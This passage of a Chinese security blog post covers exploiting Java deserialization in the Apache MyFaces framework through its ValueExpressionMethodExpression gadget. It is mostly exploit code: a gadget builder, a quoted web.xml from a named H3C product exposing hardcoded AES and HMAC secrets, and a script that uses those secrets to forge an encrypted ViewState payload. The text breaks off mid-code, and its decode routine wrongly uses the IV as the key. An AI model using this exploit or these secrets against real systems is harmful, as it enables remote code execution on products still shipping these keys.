+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613163543235.png" srcset="/img/loading.gif" lazyload alt="image-20250613163543235"></p>
+<p>默认就是jdk 反序列化，除非你自己接口实现，应该没人蛋疼去实现hessian吧</p>
+<p>获取反序列化类型，然后进行反序列化。</p>
+<h3 id="0x04-myface-自带-gadegt"><a href="#0x04-myface-自带-gadegt" class="headerlink" title="0x04 myface 自带 gadegt"></a>0x04 myface 自带 gadegt</h3><p>​ myface框架自带一条gadget。</p>
+<p>org.apache.myfaces.view.facelets.el.ValueExpressionMethodExpression</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613164400323.png" srcset="/img/loading.gif" lazyload alt="image-20250613164400323"></p>
+<p>equals和hashcode回调用getMethodExpression</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613164434910.png" srcset="/img/loading.gif" lazyload alt="image-20250613164434910"></p>
+<p>从当前facecontext中获取elcontext，然后直接getvalue，el表达式出发。</p>
+<p>注意这里是facecontext，所以构造要用FacesContext构造。</p>
+<p><img src="/2025/12/01/JSf%E6%A1%86%E6%9E%B6-myfaces-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%8E%A2%E7%B4%A2/image-20250613164624235.png" srcset="/img/loading.gif" lazyload alt="image-20250613164624235"></p>
+<p>其中属性限制是javax.el.ValueExpression的类型，从FacesContext获取，也就是用FacesContextImpl进行构造</p>
+<h3 id="0x05-gadget构造"><a href="#0x05-gadget构造" class="headerlink" title="0x05 gadget构造"></a>0x05 gadget构造</h3><figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">generatePayload</span><span class="hljs-params">(String payloads)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br><br><br>        <span class="hljs-comment">// 初始化 FacesContext 及 ELContext</span><br>        <span class="hljs-type">FacesContextImpl</span> <span class="hljs-variable">fc</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FacesContextImpl</span>((ServletContext) <span class="hljs-literal">null</span>, (ServletRequest) <span class="hljs-literal">null</span>, (ServletResponse) <span class="hljs-literal">null</span>);<br><span class="hljs-comment">//</span><br>        <span class="hljs-type">FacesELContext</span> <span class="hljs-variable">elContext</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FacesELContext</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">CompositeELResolver</span>(), fc);<br><br><br>        <span class="hljs-comment">// 使用反射将 elContext 写入 FacesContextImpl 中</span><br>        <span class="hljs-type">Field</span> <span class="hljs-variable">field</span> <span class="hljs-operator">=</span> FacesContextImplBase.class.getDeclaredField(<span class="hljs-string">&quot;_elContext&quot;</span>);<br>        field.setAccessible(<span class="hljs-literal">true</span>);<br>        field.set(fc, elContext);<br>        <span class="hljs-type">ExpressionFactory</span> <span class="hljs-variable">expressionFactory</span> <span class="hljs-operator">=</span> ExpressionFactory.newInstance();<br>        <span class="hljs-type">ValueExpression</span> <span class="hljs-variable">harmlessExpression</span> <span class="hljs-operator">=</span> expressionFactory.createValueExpression(elContext, payloads, Object.class);<br><br>        <span class="hljs-type">ValueExpressionMethodExpression</span> <span class="hljs-variable">expression</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ValueExpressionMethodExpression</span>(harmlessExpression);<br><br>        <span class="hljs-type">HashMap</span>&lt;Object, Object&gt; <span class="hljs-variable">hashMap</span> <span class="hljs-operator">=</span> utils.makeMap(expression, expression);<br><br>        <span class="hljs-keyword">return</span> hashMap;<br>    &#125;<br></code></pre></td></tr></table></figure>
+
+<p>避免序列化的时候出触发</p>
+<h3 id="0x06-现实世界中列子"><a href="#0x06-现实世界中列子" class="headerlink" title="0x06 现实世界中列子"></a>0x06 现实世界中列子</h3><p>h3c的某厂品的配置</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br></pre></td><td class="code"><pre><code class="hljs java">&lt;servlet&gt;<br>    &lt;servlet-name&gt;Faces Servlet&lt;/servlet-name&gt;<br>    &lt;servlet-class&gt;javax.faces.webapp.FacesServlet&lt;/servlet-class&gt;<br>    &lt;load-on-startup&gt;<span class="hljs-number">1</span>&lt;/load-on-startup&gt;<br>&lt;/servlet&gt;<br><br>&lt;servlet-mapping&gt;<br>    &lt;servlet-name&gt;Faces Servlet&lt;/servlet-name&gt;<br>    &lt;url-pattern&gt;*.xhtml&lt;/url-pattern&gt;<br>&lt;/servlet-mapping&gt;<br>&lt;context-param&gt;<br>    &lt;param-name&gt;javax.faces.FACELETS_SKIP_COMMENTS&lt;/param-name&gt;<br>    &lt;param-value&gt;<span class="hljs-literal">true</span>&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br>&lt;context-param&gt;<br>    &lt;param-name&gt;facelets.BUILD_BEFORE_RESTORE&lt;/param-name&gt;<br>    &lt;param-value&gt;<span class="hljs-literal">true</span>&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br>&lt;context-param&gt;<br>    &lt;description&gt;Indicate the encryption algorithm used <span class="hljs-keyword">for</span> encrypt the view state.&lt;/description&gt;<br>    &lt;param-name&gt;org.apache.myfaces.ALGORITHM&lt;/param-name&gt;<br>    &lt;!-- See http:<span class="hljs-comment">//java.sun.com/j2se/1.4.2/docs/guide/security/jce/JCERefGuide.html</span><br>        <span class="hljs-keyword">for</span> details --&gt;<br>    &lt;param-value&gt;AES&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br><br>&lt;context-param&gt;<br>    &lt;description&gt;Defines the <span class="hljs-keyword">default</span> mode and padding used <span class="hljs-keyword">for</span> the encryption algorithm&lt;/description&gt;<br>    &lt;param-name&gt;org.apache.myfaces.ALGORITHM.PARAMETERS&lt;/param-name&gt;<br>    &lt;param-value&gt;CBC/PKCS5Padding&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br><br>&lt;context-param&gt;<br>    &lt;description&gt;Defines the <span class="hljs-type">initialization</span> <span class="hljs-title function_">vector</span> <span class="hljs-params">(Base64 encoded)</span> used <span class="hljs-keyword">for</span> the encryption<br>        algorithm. Note its usage depends on the algorithm config used, that means it must<br>        be defined <span class="hljs-keyword">if</span> CBC mode is used and could not <span class="hljs-keyword">if</span> ECB mode is used&lt;/description&gt;<br>    &lt;param-name&gt;org.apache.myfaces.ALGORITHM.IV&lt;/param-name&gt;<br>    &lt;param-value&gt;NzY1NDMyMTA3NjU0MzIxMA==&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br><br>&lt;context-param&gt;<br>    &lt;description&gt;Indicate the algorithm used to calculate the Message Authentication Code that<br>        is added to the view state.&lt;/description&gt;<br>    &lt;param-name&gt;org.apache.myfaces.MAC_ALGORITHM&lt;/param-name&gt;<br>    &lt;param-value&gt;HmacSHA1&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br>&lt;context-param&gt;<br>    &lt;description&gt;Defines <span class="hljs-type">the</span> <span class="hljs-title function_">secret</span> <span class="hljs-params">(Base64 encoded)</span> used to initialize the secret key <span class="hljs-keyword">for</span> encryption<br>        algorithm. The size of it depends on the algorithm used <span class="hljs-keyword">for</span> encryption&lt;/description&gt;<br>    &lt;param-name&gt;org.apache.myfaces.SECRET&lt;/param-name&gt;<br>    &lt;param-value&gt;MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTIz&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br><br>&lt;context-param&gt;<br>    &lt;description&gt;<br>        Define the <span class="hljs-type">initialization</span> <span class="hljs-title function_">code</span> <span class="hljs-params">(Base64 encoded)</span> that are used to initialize the secret key used<br>        on the Message Authentication Code algorithm. The size of it depends on the algorithm used <span class="hljs-keyword">for</span> mac calculation<br>    &lt;/description&gt;<br>    &lt;param-name&gt;org.apache.myfaces.MAC_SECRET&lt;/param-name&gt;<br>    &lt;param-value&gt;aW1jX3BsYXQ=&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br>&lt;context-param&gt;<br>    &lt;param-name&gt;org.apache.myfaces.SECRET.CACHE&lt;/param-name&gt;<br>    &lt;param-value&gt;<span class="hljs-literal">false</span>&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br>&lt;context-param&gt;<br>    &lt;param-name&gt;org.apache.myfaces.MAC_SECRET.CACHE&lt;/param-name&gt;<br>    &lt;param-value&gt;<span class="hljs-literal">false</span>&lt;/param-value&gt;<br>&lt;/context-param&gt;<br><br>&lt;context-param&gt;<br>    &lt;param-name&gt;org.apache.myfaces.ERROR_HANDLING&lt;/param-name&gt;<br>    &lt;param-value&gt;<span class="hljs-literal">false</span>&lt;/param-value&gt;<br>&lt;/context-param&gt;<br></code></pre></td></tr></table></figure>
+
+<p>从配置文件知道是aes和hamcsha1对应key MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTIz 和NzY1NDMyMTA3NjU0MzIxMA&#x3D;&#x3D; 还有mac secert aW1jX3BsYXQ&#x3D;。</p>
+<p>编写脚本</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br><span class="line">118</span><br><span class="line">119</span><br><span class="line">120</span><br><span class="line">121</span><br><span class="line">122</span><br><span class="line">123</span><br><span class="line">124</span><br><span class="line">125</span><br><span class="line">126</span><br><span class="line">127</span><br><span class="line">128</span><br><span class="line">129</span><br><span class="line">130</span><br><span class="line">131</span><br><span class="line">132</span><br><span class="line">133</span><br><span class="line">134</span><br><span class="line">135</span><br><span class="line">136</span><br><span class="line">137</span><br><span class="line">138</span><br><span class="line">139</span><br><span class="line">140</span><br><span class="line">141</span><br><span class="line">142</span><br><span class="line">143</span><br><span class="line">144</span><br><span class="line">145</span><br><span class="line">146</span><br><span class="line">147</span><br><span class="line">148</span><br><span class="line">149</span><br><span class="line">150</span><br><span class="line">151</span><br><span class="line">152</span><br><span class="line">153</span><br><span class="line">154</span><br><span class="line">155</span><br><span class="line">156</span><br><span class="line">157</span><br><span class="line">158</span><br><span class="line">159</span><br><span class="line">160</span><br><span class="line">161</span><br><span class="line">162</span><br><span class="line">163</span><br><span class="line">164</span><br><span class="line">165</span><br><span class="line">166</span><br><span class="line">167</span><br><span class="line">168</span><br><span class="line">169</span><br><span class="line">170</span><br><span class="line">171</span><br><span class="line">172</span><br><span class="line">173</span><br><span class="line">174</span><br><span class="line">175</span><br><span class="line">176</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">package</span> org.example;<br><br><span class="hljs-keyword">import</span> org.apache.myfaces.context.servlet.FacesContextImpl;<br><span class="hljs-keyword">import</span> org.apache.myfaces.context.servlet.FacesContextImplBase;<br><span class="hljs-keyword">import</span> org.apache.myfaces.el.CompositeELResolver;<br><span class="hljs-keyword">import</span> org.apache.myfaces.el.unified.FacesELContext;<br><span class="hljs-keyword">import</span> org.apache.myfaces.shared.util.StateUtils;<br><span class="hljs-keyword">import</span> org.apache.myfaces.view.facelets.el.ValueExpressionMethodExpression;<br><span class="hljs-keyword">import</span> org.yaml.snakeyaml.util.UriEncoder;<br><br><span class="hljs-keyword">import</span> javax.crypto.Cipher;<br><span class="hljs-keyword">import</span> javax.crypto.Mac;<br><span class="hljs-keyword">import</span> javax.crypto.SecretKey;<br><span class="hljs-keyword">import</span> javax.crypto.spec.IvParameterSpec;<br><span class="hljs-keyword">import</span> javax.crypto.spec.SecretKeySpec;<br><span class="hljs-keyword">import</span> javax.el.ELContext;<br><span class="hljs-keyword">import</span> javax.el.ELManager;<br><span class="hljs-keyword">import</span> javax.el.ExpressionFactory;<br><span class="hljs-keyword">import</span> javax.el.ValueExpression;<br><span class="hljs-keyword">import</span> javax.servlet.ServletContext;<br><span class="hljs-keyword">import</span> javax.servlet.ServletRequest;<br><span class="hljs-keyword">import</span> javax.servlet.ServletResponse;<br><span class="hljs-keyword">import</span> java.io.ByteArrayInputStream;<br><span class="hljs-keyword">import</span> java.io.ByteArrayOutputStream;<br><span class="hljs-keyword">import</span> java.io.IOException;<br><span class="hljs-keyword">import</span> java.io.ObjectInputStream;<br><span class="hljs-keyword">import</span> java.lang.reflect.Field;<br><span class="hljs-keyword">import</span> java.security.MessageDigest;<br><span class="hljs-keyword">import</span> java.util.Arrays;<br><span class="hljs-keyword">import</span> java.util.Base64;<br><span class="hljs-keyword">import</span> java.util.HashMap;<br><span class="hljs-keyword">import</span> java.util.Hashtable;<br><span class="hljs-keyword">import</span> java.util.zip.GZIPInputStream;<br><span class="hljs-keyword">import</span> java.util.zip.GZIPOutputStream;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">aesenc</span> &#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">byte</span>[] <span class="hljs-title function_">aencode</span><span class="hljs-params">(<span class="hljs-type">byte</span>[] insecure)</span> &#123;<br>        <span class="hljs-keyword">try</span> &#123;<br>            <span class="hljs-comment">// 使用与解密相同的Base64密钥和IV</span><br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">SECRETbytes</span> <span class="hljs-operator">=</span> Base64.getDecoder().decode(<span class="hljs-string">&quot;MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTIz&quot;</span>.getBytes());<br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">MacSecret</span> <span class="hljs-operator">=</span> Base64.getDecoder().decode(<span class="hljs-string">&quot;aW1jX3BsYXQ=&quot;</span>.getBytes());<br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">_iv</span> <span class="hljs-operator">=</span> Base64.getDecoder().decode(<span class="hljs-string">&quot;NzY1NDMyMTA3NjU0MzIxMA==&quot;</span>.getBytes());<br><br>            <span class="hljs-type">String</span> <span class="hljs-variable">Algorithm</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;AES&quot;</span>;<br>            <span class="hljs-type">String</span> <span class="hljs-variable">MAC_ALGORITHM</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;HmacSHA1&quot;</span>;<br><br>            <span class="hljs-type">SecretKey</span> <span class="hljs-variable">secretKey</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecretKeySpec</span>(SECRETbytes, Algorithm);<br>            <span class="hljs-type">SecretKey</span> <span class="hljs-variable">macSecretKey</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecretKeySpec</span>(MacSecret, MAC_ALGORITHM);<br><br>            <span class="hljs-comment">// 初始化Cipher</span><br>            <span class="hljs-type">Cipher</span> <span class="hljs-variable">cipher</span> <span class="hljs-operator">=</span> Cipher.getInstance(<span class="hljs-string">&quot;AES/CBC/PKCS5Padding&quot;</span>);<br>            <span class="hljs-type">IvParameterSpec</span> <span class="hljs-variable">ivSpec</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IvParameterSpec</span>(_iv);<br>            cipher.init(Cipher.ENCRYPT_MODE, secretKey, ivSpec);<br><br>            <span class="hljs-comment">// 执行加密</span><br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">encrypted</span> <span class="hljs-operator">=</span> cipher.doFinal(insecure);<br><br>            <span class="hljs-comment">// 计算HMAC</span><br>            <span class="hljs-type">Mac</span> <span class="hljs-variable">mac</span> <span class="hljs-operator">=</span> Mac.getInstance(MAC_ALGORITHM);<br>            mac.init(macSecretKey);<br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">hmac</span> <span class="hljs-operator">=</span> mac.doFinal(encrypted);<br><br>            <span class="hljs-comment">// 拼接加密数据和HMAC</span><br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">result</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">byte</span>[encrypted.length + hmac.length];<br>            System.arraycopy(encrypted, <span class="hljs-number">0</span>, result, <span class="hljs-number">0</span>, encrypted.length);<br>            System.arraycopy(hmac, <span class="hljs-number">0</span>, result, encrypted.length, hmac.length);<br><br>            <span class="hljs-keyword">return</span> result;<br><br>        &#125; <span class="hljs-keyword">catch</span> (Exception e) &#123;<br>            e.printStackTrace();<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;<br>        &#125;<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">byte</span>[] <span class="hljs-title function_">adecode</span><span class="hljs-params">(<span class="hljs-type">byte</span>[] secure)</span> &#123;<br>        <span class="hljs-keyword">try</span> &#123;<br>            <span class="hljs-comment">// 使用与加密相同的密钥和IV</span><br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">SECRETbytes</span> <span class="hljs-operator">=</span> Base64.getDecoder().decode(<span class="hljs-string">&quot;NzY1NDMyMTA3NjU0MzIxMA==&quot;</span>.getBytes());<br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">MacSecret</span> <span class="hljs-operator">=</span> Base64.getDecoder().decode(<span class="hljs-string">&quot;aW1jX3BsYXQ=&quot;</span>.getBytes());<br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">_iv</span> <span class="hljs-operator">=</span> Base64.getDecoder().decode(<span class="hljs-string">&quot;NzY1NDMyMTA3NjU0MzIxMA==&quot;</span>.getBytes());<br><br>            <span class="hljs-comment">// 定义算法</span><br>            <span class="hljs-type">String</span> <span class="hljs-variable">Algorithm</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;AES&quot;</span>;<br>            <span class="hljs-type">String</span> <span class="hljs-variable">MAC_ALGORITHM</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;HmacSHA1&quot;</span>;<br><br>            <span class="hljs-comment">// 生成密钥和Mac密钥</span><br>            <span class="hljs-type">SecretKey</span> <span class="hljs-variable">secretKey</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecretKeySpec</span>(SECRETbytes, Algorithm);<br>            <span class="hljs-type">SecretKey</span> <span class="hljs-variable">macSecretKey</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecretKeySpec</span>(MacSecret, MAC_ALGORITHM);<br><br>            <span class="hljs-comment">// 计算MAC长度</span><br>            <span class="hljs-type">Mac</span> <span class="hljs-variable">mac</span> <span class="hljs-operator">=</span> Mac.getInstance(MAC_ALGORITHM);<br>            mac.init(macSecretKey);<br>            <span class="hljs-type">int</span> <span class="hljs-variable">macLength</span> <span class="hljs-operator">=</span> mac.getMacLength();<br><br>            <span class="hljs-comment">// 分离加密数据和MAC</span><br>            <span class="hljs-keyword">if</span> (secure.length &lt; macLength) &#123;<br>                <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;加密数据长度不足&quot;</span>);<br>            &#125;<br><br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">encryptedData</span> <span class="hljs-operator">=</span> Arrays.copyOfRange(secure, <span class="hljs-number">0</span>, secure.length - macLength);<br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">receivedMac</span> <span class="hljs-operator">=</span> Arrays.copyOfRange(secure, secure.length - macLength, secure.length);<br><br>            <span class="hljs-comment">// 验证MAC</span><br>            mac.update(encryptedData);<br>            <span class="hljs-type">byte</span>[] <span class="hljs-variable">calculatedMac</span> <span class="hljs-operator">=</span> mac.doFinal();<br><br>            <span class="hljs-keyword">if</span> (!MessageDigest.isEqual(receivedMac, calculatedMac)) &#123;<br>                <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecurityException</span>(<span class="hljs-string">&quot;MAC验证失败，数据可能被篡改&quot;</span>);<br>            &#125;<br><br>            <span class="hljs-comment">// 解密数据</span><br>            <span class="hljs-type">Cipher</span> <span class="hljs-variable">cipher</span> <span class="hljs-operator">=</span> Cipher.getInstance(<span class="hljs-string">&quot;AES/CBC/PKCS5Padding&quot;</span>);<br>            <span class="hljs-type">IvParameterSpec</span> <span class="hljs-variable">ivSpec</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IvParameterSpec</span>(_iv);<br>            cipher.init(Cipher.DECRYPT_MODE, secretKey, ivSpec);<br><br>            <span class="hljs-keyword">return</span> cipher.doFinal(encryptedData);<br><br>        &#125; <span class="hljs-keyword">catch</span> (Exception e) &#123;<br>            e.printStackTrace();<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;<br>        &#125;<br>    &#125;<br><br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">byte</span>[] <span class="hljs-title function_">gzipCompress</span><span class="hljs-params">(<span class="hljs-type">byte</span>[] data)</span> <span class="hljs-keyword">throws</span> IOException &#123;<br>        <span class="hljs-keyword">if</span> (data == <span class="hljs-literal">null</span> || data.length == <span class="hljs-number">0</span>) &#123;<br>            <span class="hljs-keyword">return</span> data;<br>        &#125;<br>        <span class="hljs-type">ByteArrayOutputStream</span> <span class="hljs-variable">bos</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ByteArrayOutputStream</span>();<br>        <span class="hljs-keyword">try</span> (<span class="hljs-type">GZIPOutputStream</span> <span class="hljs-variable">gzip</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">GZIPOutputStream</span>(bos)) &#123;<br>            gzip.write(data);<br>            <span class="hljs-comment">// 关闭流前调用finish确保所有数据写出</span><br>            gzip.finish();<br>        &#125;<br>        <span class="hljs-keyword">return</span> bos.toByteArray();<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">main</span><span class="hljs-params">(String[] args)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br><br>        <span class="hljs-type">String</span> <span class="hljs-variable">expr</span> <span class="hljs-operator">=</span><span class="hljs-string">&quot;$&#123;&#125;&quot;</span>;<br><br>        System.out.println(expr);<br><br><br>        <span class="hljs-type">byte</span>[] <span class="hljs-variable">serialize</span> <span class="hljs-operator">=</span> utils.serialize(generatePayload(expr));<br>        <span class="hljs-comment">// 加密</span><br>        <span class="hljs-type">byte</span>[] <span class="hljs-variable">aencpde</span> <span class="hljs-operator">=</span> aencode(serialize);<br>        <span class="hljs-type">byte</span>[] <span class="hljs-variable">finalenc</span> <span class="hljs-operator">=</span> StateUtils.encode(aencpde);<br>        System.out.println(UriEncoder.encode(<span class="hljs-keyword">new</span> <span class="hljs-title class_">String</span>(finalenc)));<br><br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">generatePayload</span><span class="hljs-params">(String payloads)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br><br><br>        <span class="hljs-comment">// 初始化 FacesContext 及 ELContext</span><br>        <span class="hljs-type">FacesContextImpl</span> <span class="hljs-variable">fc</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FacesContextImpl</span>((ServletContext) <span class="hljs-literal">null</span>, (ServletRequest) <span class="hljs-literal">null</span>, (ServletResponse) <span class="hljs-literal">null</span>);<br><span class="hljs-comment">//</span><br>        <span class="hljs-type">FacesELContext</span> <span class="hljs-variable">elContext</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FacesELContext</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">CompositeELResolver</span>(), fc);<br><br><br>        <span class="hljs-comment">// 使用反射将 elContext 写入 FacesContextImpl 中</span><br>        <span class="hljs-type">Field</span> <span class="hljs-variable">field</span> <span class="hljs-operator">=</span> FacesContextImplBase.class.getDeclaredField(<span class="hljs-string">&quot;_elContext&quot;</span>);<br>        field.setAccessible(<span class="hljs-literal">true</span>);<br>        field.set(fc, elContext);<br>        <span class="hljs-type">ExpressionFactory</span> <span class="hljs-variable">expressionFactory</span> <span class="hljs-operator">=</span> ExpressionFactory.newInstance();<br>        <span class="hljs-type">ValueExpression</span> <span class="hljs-variable">harmlessExpression</span> <span class="hljs-operator">=</span> expressionFactory.createValueExpression(elContext, payloads, Object.class);<br><br>        <span class="hljs-type">ValueExpressionMethodExpression</span> <span class="hljs-variable">expression</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ValueExpressionMethodExpression</span>(harmlessExpression);<br><br>        